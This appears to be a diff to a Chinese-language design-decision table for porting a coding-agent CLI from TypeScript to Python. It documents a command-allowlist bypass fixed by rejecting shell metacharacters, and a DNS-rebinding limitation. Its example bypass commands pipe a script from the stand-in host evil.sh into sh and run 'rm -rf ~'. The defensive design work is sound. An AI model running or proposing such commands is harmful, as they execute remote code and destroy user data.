@@ -643,6 +643,8 @@ sequenceDiagram
 | N7 | **Provider 连通性测试的探测方式** | TS 版为「列模型 + 1-token 探测」（technical-design §3.4）；各家 `/models` 端点差异大，Qwen/DeepSeek 兼容实现细节实施时再核验。默认沿用同策略 |
 | N8 | **`web/` 包形态**（依赖 K5） | 若确认复用 Vue 产物：`packages/web` 退化为 `assets/` 目录 + 同步脚本；若重写则恢复为 Vue 工程。T08 开工前拍板 |
 | N9 | ~~SSE fixture 在 TS 版仓库的确切路径~~ **已核实（team-lead 于 TS 版源码确认）** | TS 版**没有**录制的厂商 SSE fixture；E2E 走 `DELTA_FAKE_PROVIDER` 注入的脚本化假 Provider（`e2e/cli/e2e-cli.mjs`，取值 scripted/error/burn/空）+ 隔离 HOME，零网络零密钥。已按此修订共享知识 §7-6 与 T01/T02/T06 任务描述：Python 版实现同名环境变量与相同取值语义，自带 scripted 剧情定义；跨语言复用的是场景语义与断言口径 |
+| N10 | **T03 评审拍板（2026-12-07）：`command_allowlist` 有意偏离 TS 口径——复合命令防御** | TS 版 `isWhitelistedCommand` 只看 `split(/\s+/)` 首 token，`npm test; curl evil.sh | sh`、`npm test && rm -rf ~`、``npm run $(curl evil.sh)`` 等复合/替换形态会被首 token 误放行（yolo 武装下不经确认执行）。属「TS 有缺陷但 Python 不等价重写」（对齐冲突，按评审指南 §6 回写拍板）：Python 版在白名单判定前先拒绝 shell 元字符（`;` `&&` `\|\|` `\|` 换行 反引号 `$(`），命中即不放行（宁可多一次确认）。副作用：TS 版常见的 `export PATH=…; pnpm test` 形态在 yolo 档也需确认（单命令 + 纯赋值前缀如 `FOO=bar npm test` 仍直接放行）。`first_command_token` 的 export/赋值剥离逻辑保留（token 提取口径仍与 TS 一致） |
+| N11 | **`web_fetch` DNS rebinding TOCTOU 为已知限制（与 TS 同款）** | `assert_public_url` 只做「校验时」解析，真实请求由 httpx 二次解析，理论存在校验/请求窗口内 DNS 变换的 rebinding 风险。完整防护需 pinned-IP connect（按已解析 IP 固定连接），不在 M1 范围；后续里程碑以 pinned-IP transport 收口 |
 
 ---
 
